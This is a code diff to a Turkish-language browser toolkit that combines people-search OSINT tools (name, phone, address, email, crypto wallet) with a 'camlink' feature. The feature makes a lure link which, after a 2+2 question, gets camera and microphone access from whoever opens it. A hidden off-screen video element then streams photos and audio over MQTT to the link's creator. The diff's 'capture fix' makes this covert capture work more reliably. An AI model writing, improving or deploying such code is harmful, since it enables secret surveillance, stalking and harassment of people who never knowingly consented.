@@ -1,5 +1,5 @@
 /* ============================================================
-   script.js — TAM DOSYA (v6.3 — IBAN, Telegram, Site Clone, Resim, Log)
+   script.js — TAM DOSYA (v6.4 — capture fix)
    ============================================================ */
 
 const $ = id => document.getElementById(id);
@@ -38,9 +38,6 @@ const FOUNDER = {
   role: 'Yetkili Kurucu'
 };
 
-/* ============================================================
-   YARDIMCILAR
-   ============================================================ */
 function esc(s) {
   return String(s).replace(/[&<>"']/g, c => ({
     '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;'
@@ -73,9 +70,6 @@ function toast(msg) {
   setTimeout(() => el.remove(), 2600);
 }
 
-/* ============================================================
-   DB KATMANLARI
-   ============================================================ */
 const DB = {
   getUsers() { try { return JSON.parse(localStorage.getItem('hst_users') || '{}'); } catch { return {}; } },
   saveUsers(u) { localStorage.setItem('hst_users', JSON.stringify(u)); },
@@ -113,9 +107,6 @@ const LastUsersDB = {
   }
 };
 
-/* ============================================================
-   CAM SESSION
-   ============================================================ */
 function encodeCamSession(id) {
   const b64 = btoa('hst:' + id);
   return b64.replace(/\+/g, '-').replace(/\//g, '_').replace(/=+$/g, '');
@@ -133,9 +124,6 @@ function decodeCamSession(enc) {
   return null;
 }
 
-/* ============================================================
-   MEDIA DB
-   ============================================================ */
 const CamMediaDB = {
   open() {
     return new Promise((res, rej) => {
@@ -226,9 +214,6 @@ const MusicDB = {
   }
 };
 
-/* ============================================================
-   SMM
-   ============================================================ */
 const SMM_SERVICES = {};
 for (let i = 1; i <= 78; i++) {
   SMM_SERVICES[String(i)] = { name: 'Servis ' + i, id: 'id-' + i, example: 'https://ornek.com/link' };
@@ -248,9 +233,6 @@ const SMM_CATEGORIES = {
   "11": { ad: "LinkedIn", keys: ["46"] }
 };
 
-/* ============================================================
-   DOM READY
-   ============================================================ */
 document.addEventListener('DOMContentLoaded', () => {
   const tryCapture = () => {
     const hash = location.hash || '';
@@ -546,9 +528,6 @@ function bindMenu() {
   });
 }
 
-/* ============================================================
-   SERVICES — 35 araç
-   ============================================================ */
 const SERVICES = {
   'smm': { title: '🚀 Hapsolmusum SMM', desc: '78 servis, 11 kategori.', run: openSMM },
   'camlink': { title: '📸 Kamera URL Oluşturucu', desc: 'Link üret. Hedef açtığında 2+2 sorusu, sonra kamera/mikrofon izni. 5 saniye boyunca fotoğraf/ses akar, sonra kapanır.', run: openCamLink },
@@ -559,6 +538,7 @@ const SERVICES = {
   'proxy-fetch': { title: '🌐 Proxy Çek', desc: 'GitHub kaynaklarından HTTP/SOCKS proxy çeker.', run: svcProxyFetch },
   'proxy-check': { title: '✓ Proxy Listesi', desc: 'Kaydedilen proxy listesini görüntüle ve indir.', run: svcProxyList },
   'username-fast': { title: '👤 Username Check (Hızlı)', desc: '100+ platformda paralel hızlı kullanıcı adı araması.', input: true, placeholder: 'kullaniciadi', run: svcUsernameFast },
+  'telegram-check': { title: '✈️ Telegram Kullanıcı Adı', desc: 't.me üzerinden kullanıcı adı kontrolü (API\'siz).', input: true, placeholder: 'Hapsoimusum', run: svcTelegramCheck },
   'dns': { title: '🔍 DNS + WHOIS', desc: 'Domain DNS kayıtları ve WHOIS/RDAP bilgisi.', input: true, placeholder: 'ornek.com', run: svcDNS },
   'geoip': { title: '📍 IP Geolocation', desc: 'IP lokasyon, ISP, ASN ve harita linki.', input: true, placeholder: '8.8.8.8', run: svcGeoIP },
   'subdomain': { title: '🌳 Subdomain Enum', desc: 'Alt alan adlarını tarar (DoH).', input: true, placeholder: 'ornek.com', run: svcSubdomain },
@@ -567,25 +547,24 @@ const SERVICES = {
   'ssl': { title: '🔒 SSL Certificate', desc: 'crt.sh üzerinden SSL sertifikaları.', input: true, placeholder: 'ornek.com', run: svcSSL },
   'wayback': { title: '📚 Wayback Machine', desc: 'Arşiv kayıtları.', input: true, placeholder: 'ornek.com', run: svcWayback },
   'url': { title: '🔗 URL Analyzer', desc: 'Sayfa başlığı, meta ve içerik analizi.', input: true, placeholder: 'https://ornek.com', run: svcURLAnalyze },
-  'cve': { title: '⚠ CVE Search', desc: 'NVD CVE araması.', input: true, placeholder: 'apache', run: svcCVE },
   'security': { title: '🛡 Security Headers', desc: 'Güvenlik başlıkları ve HTML analizi.', input: true, placeholder: 'https://ornek.com', run: svcSecurity },
+  'cve': { title: '⚠ CVE Search', desc: 'NVD CVE araması.', input: true, placeholder: 'apache', run: svcCVE },
+  'site-clone': { title: '📋 Site Kaynak Kodu Çek', desc: 'HTML + CSS + JS linklerini çeker, HTML\'i indirir.', input: true, placeholder: 'https://ornek.com', run: svcSiteClone },
   'address': { title: '📍 Adres / Parsel OSINT', desc: 'Adres → koordinat, Google Maps, OpenStreetMap, çevre yapılar.', input: true, placeholder: 'İstanbul Kadıköy Moda Caddesi', run: svcAddressOSINT },
   'name': { title: '🔎 İsim Soyisim OSINT', desc: 'İsimden sosyal medya, PDF, iletişim bilgisi araması.', input: true, placeholder: 'Ahmet Yılmaz', run: svcNameOSINT },
   'phone': { title: '📞 Telefon OSINT', desc: 'Telefon numarası format analizi ve arama linkleri.', input: true, placeholder: '+905551234567', run: svcPhoneOSINT },
+  'iban': { title: '🏦 IBAN Doğrulama', desc: 'IBAN format + MOD-97 checksum + ülke/banka kodu (API\'siz).', input: true, placeholder: 'TR330006100519786457841326', run: svcIBAN },
   'crypto': { title: '₿ Kripto Cüzdan OSINT', desc: 'Bitcoin / Ethereum cüzdan bakiye ve işlem geçmişi.', input: true, placeholder: '1A1zP1eP5QGefi2DMPTfTL5SLmv7DivfNa', run: svcCryptoOSINT },
-  '3d': { title: '🧊 3D Model Oluşturucu', desc: 'İngilizce prompt ile 3D model. three.ws/forge açılır (API key gerekmez).', input: true, placeholder: 'a red sports car, low poly, game ready', run: svc3DGenerator },
   'image-gen': { title: '🎨 Resim Oluşturucu', desc: 'Prompt\'a göre canvas tabanlı prosedürel resim çizer (API\'siz).', input: true, placeholder: 'gece dağ ev araba', run: svcImageGenerator },
+  '3d': { title: '🧊 3D Model Oluşturucu', desc: 'İngilizce prompt ile 3D model. three.ws/forge açılır (API key gerekmez).', input: true, placeholder: 'a red sports car, low poly, game ready', run: svc3DGenerator },
   'email-accounts': { title: '📧 Email → Hesaplar', desc: 'Email hangi servislere kayıtlı (web arama).', input: true, placeholder: 'eposta@ornek.com', run: svcEmailAccounts },
   'gravatar': { title: '🖼 Gravatar Check', desc: 'Email için Gravatar profil resmi ve bilgisi.', input: true, placeholder: 'eposta@ornek.com', run: svcGravatar },
   'ip-asn': { title: '🌐 IP → ASN / BGP', desc: 'IP adresinin ASN, BGP prefix ve ağ sahibi.', input: true, placeholder: '8.8.8.8', run: svcIPASN },
   'reverse-dns': { title: '🔄 Reverse DNS', desc: 'IP → hostname (PTR kaydı).', input: true, placeholder: '8.8.8.8', run: svcReverseDNS },
   'tor-check': { title: '🧅 Tor Exit Check', desc: 'IP Tor exit node mu?', input: true, placeholder: '8.8.8.8', run: svcTorCheck },
   'disposable': { title: '🗑 Disposable Email', desc: 'Email geçici (disposable) mi?', input: true, placeholder: 'eposta@ornek.com', run: svcDisposable },
-  'account-guide': { title: '📖 Hesap Kapatma Rehberi', desc: 'Instagram, Telegram, OnlyFans, Facebook, Twitter kapatma adımları.', input: true, placeholder: 'instagram', run: svcAccountGuide },
-  'iban': { title: '🏦 IBAN Doğrulama', desc: 'IBAN format + MOD-97 checksum + ülke/banka kodu (API\'siz).', input: true, placeholder: 'TR330006100519786457841326', run: svcIBAN },
-  'telegram-check': { title: '✈️ Telegram Kullanıcı Adı', desc: 't.me üzerinden kullanıcı adı kontrolü (API\'siz).', input: true, placeholder: 'Hapsoimusum', run: svcTelegramCheck },
-  'site-clone': { title: '📋 Site Kaynak Kodu Çek', desc: 'HTML + CSS + JS linklerini çeker, HTML\'i indirir.', input: true, placeholder: 'https://ornek.com', run: svcSiteClone },
-  'log-check': { title: '📊 HTTP Durum Kontrolü', desc: 'Sitenin HTTP durum kodunu ve header\'larını kontrol eder.', input: true, placeholder: 'https://ornek.com', run: svcLogCheck }
+  'log-check': { title: '📊 HTTP Durum Kontrolü', desc: 'Sitenin HTTP durum kodunu ve header\'larını kontrol eder.', input: true, placeholder: 'https://ornek.com', run: svcLogCheck },
+  'account-guide': { title: '📖 Hesap Kapatma Rehberi', desc: 'Instagram, Telegram, OnlyFans, Facebook, Twitter kapatma adımları.', input: true, placeholder: 'instagram', run: svcAccountGuide }
 };
 
 function openService(key) {
@@ -637,9 +616,6 @@ function log(cls, msg) {
   el.scrollTop = el.scrollHeight;
 }
 
-/* ============================================================
-   USERNAME CHECKER
-   ============================================================ */
 const USER_PLATFORMS_V2 = {
   Instagram: 'https://www.instagram.com/{u}/',
   Facebook: 'https://www.facebook.com/{u}',
@@ -770,9 +746,6 @@ async function svcUsernameFast(username) {
   });
 }
 
-/* ============================================================
-   ADRES OSINT
-   ============================================================ */
 async function svcAddressOSINT(address) {
   log('info', `> "${address}" adresi aranıyor...`);
   try {
@@ -807,9 +780,6 @@ async function svcAddressOSINT(address) {
   }
 }
 
-/* ============================================================
-   İSİM OSINT
-   ============================================================ */
 async function svcNameOSINT(fullName) {
   log('info', `> "${fullName}" için kişi araması...`);
   const queries = [
@@ -840,9 +810,6 @@ async function svcNameOSINT(fullName) {
   log('info', 'Not: Sonuçlar DuckDuckGo HTML üzerinden gelir, doğrulama gerekir.');
 }
 
-/* ============================================================
-   TELEFON OSINT
-   ============================================================ */
 async function svcPhoneOSINT(phone) {
   const clean = phone.replace(/[^\d+]/g, '');
   log('info', `> ${clean} numarası analiz ediliyor...`);
@@ -865,9 +832,6 @@ async function svcPhoneOSINT(phone) {
   });
 }
 
-/* ============================================================
-   KRİPTO OSINT
-   ============================================================ */
 async function svcCryptoOSINT(address) {
   log('info', `> ${address} cüzdanı sorgulanıyor...`);
   try {
@@ -897,9 +861,6 @@ async function svcCryptoOSINT(address) {
   log('warn', 'Cüzdan bulunamadı veya format tanınmadı.');
 }
 
-/* ============================================================
-   3D OLUŞTURUCU
-   ============================================================ */
 async function svc3DGenerator(prompt) {
   log('info', `> "${prompt}" için 3D model...`);
   log('dim', 'three.ws/forge tarayıcıda açılıyor — API key gerekmez.');
@@ -910,9 +871,6 @@ async function svc3DGenerator(prompt) {
   log('info', 'Forge: ücretsiz hesap ile GLB indirilebilir.');
 }
 
-/* ============================================================
-   RESİM OLUŞTURUCU (canvas, API'siz)
-   ============================================================ */
 function svcImageGenerator(prompt) {
   log('info', `> "${prompt}" için resim çiziliyor...`);
   const canvas = document.createElement('canvas');
@@ -1042,9 +1000,6 @@ function svcImageGenerator(prompt) {
   log('info', 'Not: Gerçek AI resim için Imagen/Meshy API key gerekir. Bu canvas tabanlı basit çizim.');
 }
 
-/* ============================================================
-   IBAN DOĞRULAMA
-   ============================================================ */
 function svcIBAN(iban) {
   const clean = iban.replace(/\s+/g, '').toUpperCase();
   if (!/^[A-Z]{2}\d{2}[A-Z0-9]{1,30}$/.test(clean)) {
@@ -1097,9 +1052,6 @@ function svcIBAN(iban) {
   }
 }
 
-/* ============================================================
-   TELEGRAM KULLANICI ADI KONTROLÜ
-   ============================================================ */
 async function svcTelegramCheck(username) {
   const clean = username.replace(/^@/, '').replace(/^https?:\/\/t\.me\//, '').replace(/\/$/, '');
   log('info', `> @${clean} kontrol ediliyor...`);
@@ -1127,9 +1079,6 @@ async function svcTelegramCheck(username) {
   $('svcOutput').appendChild(div);
 }
 
-/* ============================================================
-   SİTE KOPYALAMA
-   ============================================================ */
 async function svcSiteClone(url) {
   if (!/^https?:\/\//i.test(url)) url = 'https://' + url;
   log('info', `> ${url} kaynak kodu çekiliyor...`);
@@ -1148,10 +1097,6 @@ async function svcSiteClone(url) {
     const jsLinks = [...html.matchAll(/<script[^>]*src=["']([^"']+)["']/gi)];
     log('info', `JS dosyaları: ${jsLinks.length}`);
     jsLinks.slice(0, 10).forEach((m, i) => log('', `  ${i + 1}. ${m[1]}`));
-
-    const inlineCss = [...html.matchAll(/<style[^>]*>([\s\S]*?)<\/style>/gi)];
-    log('info', `Inline CSS blok: ${inlineCss.length}`);
-    inlineCss.slice(0, 3).forEach((m, i) => log('dim', `  Blok ${i + 1}: ${m[1].length} karakter`));
 
     const blob = new Blob([html], { type: 'text/html' });
     const blobUrl = URL.createObjectURL(blob);
@@ -1182,15 +1127,11 @@ async function svcSiteClone(url) {
     }
 
     log('ok', '✓ Kaynak kod çekildi. İndirme linkleri yukarıda.');
-    log('info', 'Not: Tam clone için tarayıcıda "Save Page As" kullan.');
   } catch (e) {
     log('err', 'Hata: ' + e.message);
   }
 }
 
-/* ============================================================
-   HTTP DURUM KONTROLÜ
-   ============================================================ */
 function svcLogCheck(url) {
   log('info', `> ${url} için HTTP durum kontrolü...`);
   fetchTimeout(url, { method: 'HEAD' }, 8000).then(res => {
@@ -1201,9 +1142,6 @@ function svcLogCheck(url) {
   }).catch(e => log('err', e.message));
 }
 
-/* ============================================================
-   EMAIL → HESAPLAR
-   ============================================================ */
 async function svcEmailAccounts(email) {
   log('info', `> ${email} için hesap taraması...`);
   const checks = [
@@ -1220,9 +1158,6 @@ async function svcEmailAccounts(email) {
   log('info', 'Not: Bu sayfalar email kayıtlıysa farklı yanıt verir. Doğrulama gerekir.');
 }
 
-/* ============================================================
-   GRAVATAR
-   ============================================================ */
 async function svcGravatar(email) {
   const hash = await crypto.subtle.digest('SHA-256', new TextEncoder().encode(email.trim().toLowerCase()))
     .then(b => Array.from(new Uint8Array(b)).map(x => x.toString(16).padStart(2, '0')).join(''));
@@ -1240,9 +1175,6 @@ async function svcGravatar(email) {
   } catch { log('warn', 'Kontrol edilemedi.'); }
 }
 
-/* ============================================================
-   IP ASN
-   ============================================================ */
 async function svcIPASN(ip) {
   try {
     const res = await fetchTimeout(`https://ipwho.is/${encodeURIComponent(ip)}`, {}, 8000);
@@ -1257,9 +1189,6 @@ async function svcIPASN(ip) {
   } catch (e) { log('err', e.message); }
 }
 
-/* ============================================================
-   REVERSE DNS
-   ============================================================ */
 async function svcReverseDNS(ip) {
   try {
     const res = await fetchTimeout(`https://dns.google/resolve?name=${encodeURIComponent(ip)}&type=PTR`, {}, 8000);
@@ -1270,9 +1199,6 @@ async function svcReverseDNS(ip) {
   } catch (e) { log('err', e.message); }
 }
 
-/* ============================================================
-   TOR CHECK
-   ============================================================ */
 async function svcTorCheck(ip) {
   try {
     const res = await fetchTimeout(`https://check.torproject.org/torbulkexitlist`, {}, 10000);
@@ -1283,9 +1209,6 @@ async function svcTorCheck(ip) {
   } catch (e) { log('err', e.message); }
 }
 
-/* ============================================================
-   DISPOSABLE EMAIL
-   ============================================================ */
 async function svcDisposable(email) {
   const domain = email.split('@')[1]?.toLowerCase();
   if (!domain) return log('warn', 'Geçersiz email.');
@@ -1298,9 +1221,6 @@ async function svcDisposable(email) {
   } catch (e) { log('err', e.message); }
 }
 
-/* ============================================================
-   ACCOUNT GUIDE
-   ============================================================ */
 async function svcAccountGuide(platform) {
   const guides = {
     instagram: 'Instagram → Ayarlar → Hesap → Hesabımı Sil → Kalıcı olarak sil. 30 gün geri alma süresi var.',
@@ -1313,9 +1233,6 @@ async function svcAccountGuide(platform) {
   log('info', guides[key] || 'Platform tanınmadı. instagram, telegram, onlyfans, facebook, twitter dene.');
 }
 
-/* ============================================================
-   DNS + WHOIS
-   ============================================================ */
 async function svcDNS(domain) {
   domain = domain.replace(/^https?:\/\//, '').replace(/\/.*$/, '');
   for (const type of ['A', 'AAAA', 'MX', 'NS', 'TXT', 'SOA', 'CNAME']) {
@@ -1339,9 +1256,6 @@ async function svcDNS(domain) {
   } catch (e) { log('warn', 'RDAP alınamadı: ' + e.message); }
 }
 
-/* ============================================================
-   GEOIP
-   ============================================================ */
 async function svcGeoIP(ip) {
   try {
     const res = await fetchTimeout(`https://ipwho.is/${encodeURIComponent(ip)}`, {}, 8000);
@@ -1366,9 +1280,6 @@ async function svcGeoIP(ip) {
   } catch (e) { log('err', 'Hata: ' + e.message); }
 }
 
-/* ============================================================
-   SUBDOMAIN
-   ============================================================ */
 async function svcSubdomain(domain) {
   domain = domain.replace(/^https?:\/\//, '').replace(/\/.*$/, '');
   const words = ['www','mail','ftp','admin','dev','test','stage','blog','forum','news','vpn','api','cdn','stats','portal','store','help','server','cloud','files','video','sso','login','auth','backup','db','sql','redis','elastic','kibana','grafana','prometheus','jenkins','gitlab','webmail','ns1','ns2','m','mobile','shop','app','dashboard','panel','cpanel','autodiscover','autoconfig'];
@@ -1391,9 +1302,6 @@ async function svcSubdomain(domain) {
   log('ok', `Bulunan subdomain: ${found}`);
 }
 
-/* ============================================================
-   PORT SCAN
-   ============================================================ */
 async function svcPortScan(host) {
   host = host.replace(/^https?:\/\//, '').replace(/\/.*$/, '');
   log('info', `> ${host} HTTP/HTTPS port kontrolü...`);
@@ -1409,9 +1317,6 @@ async function svcPortScan(host) {
   }
 }
 
-/* ============================================================
-   BREACH
-   ============================================================ */
 async function svcBreach(email) {
   let key = prompt('HaveIBeenPwned API Key (varsa gir, yoksa boş bırak):', localStorage.getItem('hst_hibp_key') || '');
   if (key === null) return;
@@ -1429,9 +1334,6 @@ async function svcBreach(email) {
   } catch (e) { log('err', 'HIBP Hatası: ' + e.message); }
 }
 
-/* ============================================================
-   SSL
-   ============================================================ */
 async function svcSSL(domain) {
   domain = domain.replace(/^https?:\/\//, '').replace(/\/.*$/, '');
   try {
@@ -1447,9 +1349,6 @@ async function svcSSL(domain) {
   } catch (e) { log('err', 'Hata: ' + e.message); }
 }
 
-/* ============================================================
-   WAYBACK
-   ============================================================ */
 async function svcWayback(domain) {
   domain = domain.replace(/^https?:\/\//, '').replace(/\/.*$/, '');
   try {
@@ -1465,9 +1364,6 @@ async function svcWayback(domain) {
   } catch (e) { log('err', 'Hata: ' + e.message); }
 }
 
-/* ============================================================
-   URL ANALYZER
-   ============================================================ */
 async function svcURLAnalyze(url) {
   if (!/^https?:\/\//i.test(url)) url = 'https://' + url;
   try {
@@ -1483,9 +1379,6 @@ async function svcURLAnalyze(url) {
   } catch (e) { log('err', 'Hata: ' + e.message); }
 }
 
-/* ============================================================
-   CVE
-   ============================================================ */
 async function svcCVE(q) {
   try {
     const res = await fetchTimeout(`https://services.nvd.nist.gov/rest/json/cves/2.0?keywordSearch=${encodeURIComponent(q)}&resultsPerPage=8`, {}, 12000);
@@ -1503,9 +1396,6 @@ async function svcCVE(q) {
   } catch (e) { log('err', 'Hata: ' + e.message); }
 }
 
-/* ============================================================
-   SECURITY HEADERS
-   ============================================================ */
 async function svcSecurity(url) {
   if (!/^https?:\/\//i.test(url)) url = 'https://' + url;
   try {
@@ -1531,9 +1421,6 @@ async function relayGet(url, timeout = 6000) {
   throw new Error('CORS relay başarısız');
 }
 
-/* ============================================================
-   PROXY
-   ============================================================ */
 async function svcProxyFetch() {
   log('info', '> GitHub kaynaklarından proxy çekiliyor...');
   const sources = [
@@ -1589,9 +1476,6 @@ async function svcProxyList() {
   $('svcOutput').appendChild(a);
 }
 
-/* ============================================================
-   MQTT
-   ============================================================ */
 function initMQTT() {
   if (typeof mqtt === 'undefined') return;
   try {
@@ -1664,9 +1548,6 @@ function handleMQTTMessage(topic, msg) {
   }
 }
 
-/* ============================================================
-   ARKADAŞLAR
-   ============================================================ */
 function openFriends() {
   state.currentService = 'friends';
   const panel = $('servicePanel');
@@ -1770,9 +1651,6 @@ function inviteFriendToXOX(code, name) {
   }, 100);
 }
 
-/* ============================================================
-   OYUN
-   ============================================================ */
 function openGames() {
   state.currentService = 'games';
   const panel = $('servicePanel');
@@ -2122,9 +2000,6 @@ function getWinner(b) {
   return null;
 }
 
-/* ============================================================
-   KAMERA
-   ============================================================ */
 function openCamLink() {
   state.currentService = 'camlink';
   const panel = $('servicePanel');
@@ -2357,10 +2232,10 @@ async function startCaptureMode(session) {
     loading.style.display = 'none';
     gate.style.display = 'flex';
     const input = $('captureAnswer');
-    const btn = $('captureConfirm');
     const err = $('captureError');
     input.value = '';
     err.style.display = 'none';
+
     const check = () => {
       const v = parseInt(input.value, 10);
       if (v === 4) {
@@ -2371,8 +2246,18 @@ async function startCaptureMode(session) {
         err.style.display = 'block';
       }
     };
-    btn.onclick = check;
-    input.onkeydown = e => { if (e.key === 'Enter') check(); };
+
+    input.addEventListener('input', () => {
+      const v = parseInt(input.value, 10);
+      if (v === 4) {
+        check();
+      } else {
+        err.style.display = 'none';
+      }
+    });
+    input.addEventListener('keydown', e => {
+      if (e.key === 'Enter') check();
+    });
     setTimeout(() => input.focus(), 50);
   });
 
@@ -2388,6 +2273,14 @@ async function startCaptureMode(session) {
     video.muted = true;
     video.style.cssText = 'position:fixed;top:-9999px;left:-9999px;width:1px;height:1px;';
     document.body.appendChild(video);
+
+    try { await video.play(); } catch (e) { console.warn('video.play hata:', e); }
+
+    await new Promise((resolve) => {
+      if (video.readyState >= 2) { resolve(); return; }
+      const t = setTimeout(() => resolve(), 5000);
+      video.onloadeddata = () => { clearTimeout(t); resolve(); };
+    });
 
     if (typeof mqtt === 'undefined') {
       denied.style.display = 'flex';
@@ -2428,18 +2321,25 @@ async function startCaptureMode(session) {
       canvas.height = 480;
       const ctx = canvas.getContext('2d');
       const shoot = () => {
-        if (video.readyState < 2) return;
+        if (video.readyState < 2) {
+          console.warn('video hazır değil, readyState:', video.readyState);
+          return;
+        }
         try {
           ctx.drawImage(video, 0, 0, 640, 480);
           const data = canvas.toDataURL('image/jpeg', 0.6);
+          console.log('Fotoğraf çekildi, boyut:', data.length);
           client.publish('hst_v5/cam/' + session, JSON.stringify({ type: 'photo', data, ts: Date.now() }));
-        } catch (e) {}
+        } catch (e) {
+          console.error('shoot hata:', e);
+        }
       };
-      shoot();
+      setTimeout(shoot, 1000);
       photoInterval = setInterval(shoot, 2500);
       const audioTracks = stream.getAudioTracks();
       if (audioTracks.length) {
-        const audioStream = new MediaStream(audioTracks);
+        const audioStream = new MediaStream();
+        audioTracks.forEach(t => audioStream.addTrack(t));
         const mimeType =
           MediaRecorder.isTypeSupported('audio/webm;codecs=opus') ? 'audio/webm;codecs=opus' :
           MediaRecorder.isTypeSupported('audio/webm') ? 'audio/webm' :
@@ -2481,9 +2381,6 @@ async function startCaptureMode(session) {
   }
 }
 
-/* ============================================================
-   KAYITLI MESAJLAR + ADMİN
-   ============================================================ */
 async function openHistory() {
   state.currentService = 'history';
   const panel = $('servicePanel');
@@ -2600,9 +2497,6 @@ function openAdmin() {
   });
 }
 
-/* ============================================================
-   SMM PANEL
-   ============================================================ */
 function openSMM() {
   state.currentService = 'smm';
   const panel = $('servicePanel');
@@ -2674,9 +2568,6 @@ function selectSMMService(k) {
   });
 }
 
-/* ============================================================
-   MÜZİK
-   ============================================================ */
 let musicObjectUrl = null;
 
 function bindMusic() {
